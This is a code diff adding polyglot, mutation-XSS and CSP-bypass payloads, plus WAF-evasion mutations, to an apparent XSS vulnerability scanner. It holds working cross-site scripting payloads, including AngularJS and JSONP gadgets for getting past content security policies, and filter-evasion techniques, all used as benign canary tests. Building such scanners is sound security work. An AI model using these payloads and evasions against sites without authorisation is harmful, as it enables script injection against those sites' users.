@@ -335,6 +335,44 @@ class XSSScanner:
             elif isinstance(pr, Exception):
                 logger.debug(f"[XSS] Param test error: {pr}")
 
+        # Phase 2.5: v7.4 — If no results yet, try polyglots + mXSS + mutations
+        if not results and reflections:
+            for pname, ref in reflections.items():
+                # Try generated polyglots
+                polyglots = self._generate_polyglots()
+                for poly in polyglots[:4]:
+                    xss = await self._test_single_payload(url, pname, params, poly, session, ref.context)
+                    if xss and xss.vulnerable:
+                        xss.evidence = f"[Polyglot] {xss.evidence}"
+                        results.append(xss)
+                        break
+                if results:
+                    break
+
+                # Try mXSS payloads
+                mxss = self._generate_mxss_payloads()
+                for mx in mxss[:3]:
+                    xss = await self._test_single_payload(url, pname, params, mx, session, ref.context)
+                    if xss and xss.vulnerable:
+                        xss.evidence = f"[mXSS] {xss.evidence}"
+                        results.append(xss)
+                        break
+                if results:
+                    break
+
+        # Phase 2.75: v7.4 — CSP analysis
+        csp_info = await self._analyze_csp(url, session)
+        if csp_info["has_csp"] and csp_info["bypasses"]:
+            for pname in reflections:
+                for bypass in csp_info["bypasses"][:3]:
+                    canary = "print(1)"
+                    bp = bypass.replace("{canary}", canary)
+                    xss = await self._test_single_payload(url, pname, params, bp, session, "html_tag")
+                    if xss and xss.vulnerable:
+                        xss.evidence = f"[CSP-Bypass] {xss.evidence}"
+                        results.append(xss)
+                        break
+
         # Phase 3: DOM-based XSS
         if check_dom:
             dom_results = await self._check_dom_xss(url, session)
@@ -598,6 +636,10 @@ class XSSScanner:
                 if key in waf_key:
                     payloads = bypasses + payloads  # Bypass payloads first
                     break
+            # v7.4: Also add mutations of top payloads for WAF evasion
+            top_payloads = payloads[:3]
+            for p in top_payloads:
+                payloads.extend(self._mutate_payload(p))
 
         return payloads
 
@@ -1002,6 +1044,184 @@ class XSSScanner:
                 logger.debug(f"[XSS] Header test error ({header_name}): {e}")
 
         return results
+
+    # ──────────────────────────────────────────────────────────
+    # v7.4: Polyglot Generator
+    # ──────────────────────────────────────────────────────────
+
+    _POLYGLOT_TEMPLATES = [
+        # Multi-context escape: breaks out of tag, attr, js string, and comment simultaneously
+        '">\'--></style></script><svg/onload={canary}//>',
+        "jaVasCript:/*-/*`/*\\`/*'/*\"/**/(/* */onerror={canary} )///>",
+        "<svg%20onload={canary}//",
+        "'\"--></title></textarea></script><svg/onload={canary}//>",
+        "-->'\"--></style></script><details open ontoggle={canary}//>",
+        "{{constructor.constructor('{canary}')()}}",
+        "</ScRiPt><ImG sRc=x OnErRoR={canary}//>",
+        '<math><mtext></table><mglyph><svg xmlns="http://www.w3.org/2000/svg"><mtext><textarea><path id="</textarea><img onerror={canary} src=1>">',
+    ]
+
+    # mXSS payloads — mutation-based XSS (exploits browser HTML parser quirks)
+    _MXSS_PAYLOADS = [
+        '<svg><![CDATA[><image>]]><title>]&gt;</title><a id="</a><a href="javascript:{canary}">xx</a>',
+        '<math><mtext><table><mglyph><style><!--</style><img title="--><img src=x onerror={canary}>//">',
+        '<form><math><mtext></form><form><mglyph><svg><mtext><textarea><path id="</textarea><img onerror={canary} src=1>">',
+        '<svg><desc><noscript><style></desc></noscript></svg><img src=1 onerror={canary}>',
+        '<svg><foreignObject><p><style>/*</style><p title="*/</p><img src=x onerror={canary}>">',
+    ]
+
+    # CSP bypass techniques
+    _CSP_BYPASSES = {
+        "unsafe-inline": [
+            '<script>{canary}</script>',
+            '<svg onload={canary}>',
+        ],
+        "unsafe-eval": [
+            '<img src onerror="eval(atob(\'cHJpbnQoMSk=\'))">',
+        ],
+        "nonce": [
+            # If we can find a nonce in the page
+            '<script nonce="{nonce}">{canary}</script>',
+        ],
+        "*.googleapis.com": [
+            '<script src="https://accounts.google.com/o/oauth2/revoke?callback={canary}"></script>',
+        ],
+        "*.cloudflare.com": [
+            '<script src="https://cdnjs.cloudflare.com/ajax/libs/angular.js/1.6.0/angular.min.js"></script>'
+            '<div ng-app>{{"".constructor.constructor(\'alert(1)\')()}}',
+        ],
+        "*.jsdelivr.net": [
+            '<script src="https://cdn.jsdelivr.net/npm/angular@1.6.0/angular.min.js"></script>'
+            '<div ng-app>{{"".constructor.constructor(\'alert(1)\')()}}',
+        ],
+    }
+
+    def _generate_polyglots(self, canary: str = "print(1)") -> List[str]:
+        """Generate dynamic polyglot payloads with the given canary."""
+        payloads = []
+        for tmpl in self._POLYGLOT_TEMPLATES:
+            payloads.append(tmpl.replace("{canary}", canary))
+        return payloads
+
+    def _generate_mxss_payloads(self, canary: str = "print(1)") -> List[str]:
+        """Generate mutation-XSS payloads."""
+        payloads = []
+        for tmpl in self._MXSS_PAYLOADS:
+            payloads.append(tmpl.replace("{canary}", canary))
+        return payloads
+
+    async def _analyze_csp(self, url: str, session: aiohttp.ClientSession) -> Dict[str, any]:
+        """Analyze Content-Security-Policy headers for bypass opportunities.
+
+        Returns:
+            Dict with keys: has_csp, directives, bypasses, nonce
+        """
+        result = {"has_csp": False, "directives": {}, "bypasses": [], "nonce": ""}
+
+        try:
+            async with session.get(url, ssl=False,
+                                  timeout=aiohttp.ClientTimeout(total=self.timeout)) as resp:
+                csp_header = resp.headers.get("Content-Security-Policy", "")
+                body = await resp.text(errors='replace')
+        except Exception:
+            return result
+
+        if not csp_header:
+            return result
+
+        result["has_csp"] = True
+
+        # Parse CSP directives
+        for directive in csp_header.split(";"):
+            directive = directive.strip()
+            if not directive:
+                continue
+            parts = directive.split()
+            if parts:
+                key = parts[0].lower()
+                values = parts[1:] if len(parts) > 1 else []
+                result["directives"][key] = values
+
+        # Check for bypass opportunities
+        script_src = result["directives"].get("script-src", [])
+        default_src = result["directives"].get("default-src", [])
+        sources = script_src or default_src
+
+        for src in sources:
+            src_lower = src.lower().strip("'")
+            if src_lower in self._CSP_BYPASSES:
+                result["bypasses"].extend(self._CSP_BYPASSES[src_lower])
+            # Check for whitelisted CDNs
+            for cdn_pattern, bypass_payloads in self._CSP_BYPASSES.items():
+                if cdn_pattern.startswith("*") and cdn_pattern[1:] in src_lower:
+                    result["bypasses"].extend(bypass_payloads)
+
+        # Extract nonce if present
+        nonce_match = re.search(r"'nonce-([^']+)'", csp_header)
+        if nonce_match:
+            result["nonce"] = nonce_match.group(1)
+
+        # Also try to find nonce in page HTML
+        if not result["nonce"]:
+            html_nonce = re.search(r'<script[^>]+nonce=["\']([^"\']+)', body)
+            if html_nonce:
+                result["nonce"] = html_nonce.group(1)
+
+        if result["nonce"]:
+            for i, bp in enumerate(result["bypasses"]):
+                result["bypasses"][i] = bp.replace("{nonce}", result["nonce"])
+
+        return result
+
+    def _mutate_payload(self, payload: str) -> List[str]:
+        """Generate mutations of a payload to bypass filters.
+
+        Applies encoding, case randomization, and structural modifications.
+        """
+        mutations = []
+
+        # Case randomization
+        case_rand = ""
+        for ch in payload:
+            if ch.isalpha() and random.random() > 0.5:
+                case_rand += ch.upper() if ch.islower() else ch.lower()
+            else:
+                case_rand += ch
+        if case_rand != payload:
+            mutations.append(case_rand)
+
+        # Double URL encoding
+        mutations.append(quote(quote(payload)))
+
+        # HTML entity encoding of key chars
+        entity_map = {'<': '&lt;', '>': '&gt;', '"': '&quot;', "'": '&#x27;', '/': '&#x2F;'}
+        # Partial encoding — only encode some chars
+        partial = payload
+        for ch, ent in entity_map.items():
+            if ch in partial and random.random() > 0.5:
+                partial = partial.replace(ch, ent, 1)
+        if partial != payload:
+            mutations.append(partial)
+
+        # Unicode normalization bypass
+        unicode_map = {'<': '\\u003c', '>': '\\u003e', '"': '\\u0022', "'": '\\u0027'}
+        uni_payload = payload
+        for ch, uni in unicode_map.items():
+            uni_payload = uni_payload.replace(ch, uni)
+        if uni_payload != payload:
+            mutations.append(uni_payload)
+
+        # Null byte injection
+        mutations.append(payload.replace('<', '<%00'))
+
+        # Tab/newline insertion in tag names
+        if '<svg' in payload.lower():
+            mutations.append(payload.replace('<svg', '<svg\t'))
+            mutations.append(payload.replace('<svg', '<svg\n'))
+        if '<img' in payload.lower():
+            mutations.append(payload.replace('<img', '<img\t'))
+
+        return mutations[:6]  # Cap at 6 mutations
 
     # ──────────────────────────────────────────────────────────
     # Utility
